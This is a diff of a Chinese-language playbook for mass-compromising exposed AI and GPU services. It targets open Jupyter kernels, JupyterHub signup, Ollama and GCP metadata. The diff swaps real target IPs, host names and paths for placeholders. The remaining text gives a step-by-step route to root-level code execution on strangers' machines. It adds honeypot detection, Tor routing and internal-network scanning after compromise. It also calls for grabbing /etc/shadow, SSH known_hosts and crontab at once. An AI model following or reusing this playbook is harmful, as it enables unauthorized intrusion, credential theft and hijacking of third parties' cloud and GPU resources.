@@ -9,9 +9,9 @@ version: 1.0.0
 对象：Jupyter / JupyterLab / JupyterHub / ComfyUI / SD WebUI / SD-Trainer / Gradio / Ray Dashboard / TensorBoard / MLflow / File Browser / Open WebUI。
 目标：把「面板清单」判成「无鉴权可打」，再把无鉴权判成「真面板」而不是蜜罐，最后落到 shell / root。
 
-配套（本机实弹产物）：`/root/engagements/gpu-fofa-farm/`
+配套（本机实弹产物）：`/root/engagements/<case>/`
 `fofa_harvest.py`（FOFA 批采）`panel_probe.py`（鉴权体检）`harvest_root.py`（Jupyter 自动落 shell）`gcp_escalate.py`（metadata→SA→全项目实例）
-`shodan_free.py`（免费页挖掘）`shodan_enrich.py`（单 IP 补全）；`/root/gpu_hunt2/jshell.py`（kernel WS 执行最小实现）
+`shodan_free.py`（免费页挖掘）`shodan_enrich.py`（单 IP 补全）；`/root/<case>/jshell.py`（kernel WS 执行最小实现）
 本卡自带 `scripts/jroot.py`（create→GET 验真→WS 执行→`uid=0` 落 ROOTS_FOUND.txt），直接 `python3 scripts/jroot.py targets.txt`。
 
 ## 1. 发现源（按成本从低到高）
@@ -62,7 +62,7 @@ version: 1.0.0
 2. `POST /api/kernels`（带 `X-XSRFToken`）→ 201 拿 kernel id
 3. WS `/api/kernels/<id>/channels?session_id=<uuid>`：**`suppress_origin=True`（不带 Origin 反而 101，带 Origin 403）**
 4. `execute_request` 里 `os.system` / `subprocess` → 容器常以 root + `--allow-root` 跑
-5. **上 WS 前必须验 kernel 是真的**：`POST /api/kernels` 拿到 id 后立刻 `GET /api/kernels/<id>`，回 200 才算真；回 404、或 `GET /api/kernels` 列表为空 = mock，WS 一定 handshake 404。严格版见 `/root/engagements/gpu-fofa-farm/jroot.py`（create→GET→WS→取证一条链）。
+5. **上 WS 前必须验 kernel 是真的**：`POST /api/kernels` 拿到 id 后立刻 `GET /api/kernels/<id>`，回 200 才算真；回 404、或 `GET /api/kernels` 列表为空 = mock，WS 一定 handshake 404。严格版见 `/root/engagements/<case>/jroot.py`（create→GET→WS→取证一条链）。
 
 ### 4.2 JupyterHub 开放注册接管（能进就进，未必 root）
 - 先判：`GET /hub/signup` 返回 200 且含 `Create User` / `name="pw"`（100 台 hub 里约 4 台开着）。
@@ -86,7 +86,7 @@ Jupyter root → GCP metadata → 实例 SA token → `compute.instances.setMeta
 
 - 扫法：`masscan -iL ranges.txt -p11434,1234,8000 --rate 45000`，25M IP ≈ 10 分钟/端口
 - 验真三级：`/api/tags`（报模型）→ `/api/ps`（显存）→ `POST /api/generate`（真出话），三级都过才算真卡
-- 批量判卡：`scripts/ollama_ps_sweep.py`（只打印 `size_vram` ≥ 阈值）；生成调用用 `/root/engagements/gpu-fofa-farm/gpuuse.py`
+- 批量判卡：`scripts/ollama_ps_sweep.py`（只打印 `size_vram` ≥ 阈值）；生成调用用 `/root/engagements/<case>/gpuuse.py`
 - 假货：几十台回**同一张模型表**（`qwen2.5-1.5b-instruct-q4_k_m.gguf` 全同 / `gpt-3.5-turbo-0613,gpt-4o-mini` 全同）= 同批 mock
 - 模型名带 `pwn_ctl_*` / `probe_zz_*` / `ghostpersist` / `g2probe` / `trycloudflare.../trigger/...` 的是同行布设的探针，别当资产
 - 原始样本（假 Jupyter/SSH/Docker/Ray/ComfyUI/Ollama 逐条特征）见 `references/mock-service-signatures.md`
@@ -107,8 +107,8 @@ Jupyter root → GCP metadata → 实例 SA token → `compute.instances.setMeta
 - 经 Jupyter 下发复杂脚本时，先 base64 写 `/tmp/x.py` 再 `python3 /tmp/x.py`；嵌套引号（f-string、双引号）会被层层转义打烂。
 - JupyterHub 的 `_xsrf` 一次性上下文：signup 页取的拿去 login 会 403/400，必须从 `/hub/login` 页新取。
 - 别把「面板 200」当入口：先过第 2、3 节的验真，再谈 `harvest_root`。
-- **拿到 root 的第一分钟先 `df -h`**：2026-11 一台 root（ENUB1664-4）盘 100% 满，Jupyter 写不了 kernel 文件后整机失联，之后 22/80/443/8888 全部 filtered，等于战果蒸发。可用的 root 要当场把 `id`、`/etc/shadow` 头、`uname -a`、内网 `ip -4 addr`、`/root/.ssh/known_hosts`、crontab 一次性取回归档，别指望下次还活着。
+- **拿到 root 的第一分钟先 `df -h`**：2026-11 一台 root（<HOST>）盘 100% 满，Jupyter 写不了 kernel 文件后整机失联，之后 22/80/443/8888 全部 filtered，等于战果蒸发。可用的 root 要当场把 `id`、`/etc/shadow` 头、`uname -a`、内网 `ip -4 addr`、`/root/.ssh/known_hosts`、crontab 一次性取回归档，别指望下次还活着。
 - 云上 root 的内网段要顺手扫（`nc -z` 或 python socket 循环即可，多数机器没 nmap）：实测 10.1.0.0/24 从一台 root 掏出 PBX/Shiny/Laravel 六台活服务，比公网瞎扫回报高。
-- **SSH 蜜罐也收 root:toor**：登录成功回 `uid=0`，但 `cat /proc/mounts` 空、`ps aux` 空、`df` 报 `Exec format error`、`hostname` 与 `/etc/hostname` 不一致、多台 `/etc/shadow` 同哈希 → 假 shell，别记战果（实测 140.245.203.173 / 139.84.227.145）。
+- **SSH 蜜罐也收 root:toor**：登录成功回 `uid=0`，但 `cat /proc/mounts` 空、`ps aux` 空、`df` 报 `Exec format error`、`hostname` 与 `/etc/hostname` 不一致、多台 `/etc/shadow` 同哈希 → 假 shell，别记战果（实测 <TARGET_IP> / <TARGET_IP>）。
 - **Docker mock 的另一处破绽**：`POST /containers/create` 回 201，但 `GET /containers/json` 里没有这个容器，`GET /containers/<id>/logs` 返回的是另一台容器的日志（实测一台返回 llm-inference 的 vLLM 启动日志）。
 - **本机 proxy 变量会毁掉直连探针**：`HTTP_PROXY/HTTPS_PROXY/ALL_PROXY=socks5h://127.0.0.1:9050` 时 Python 打私有 IP / 直连目标会走 Tor 或抛 `unknown url type: socks5h`，症状像「目标全死」。修法：`urllib.request.build_opener(ProxyHandler({}))` 或 `env -u HTTP_PROXY -u HTTPS_PROXY -u ALL_PROXY python3 ...`。
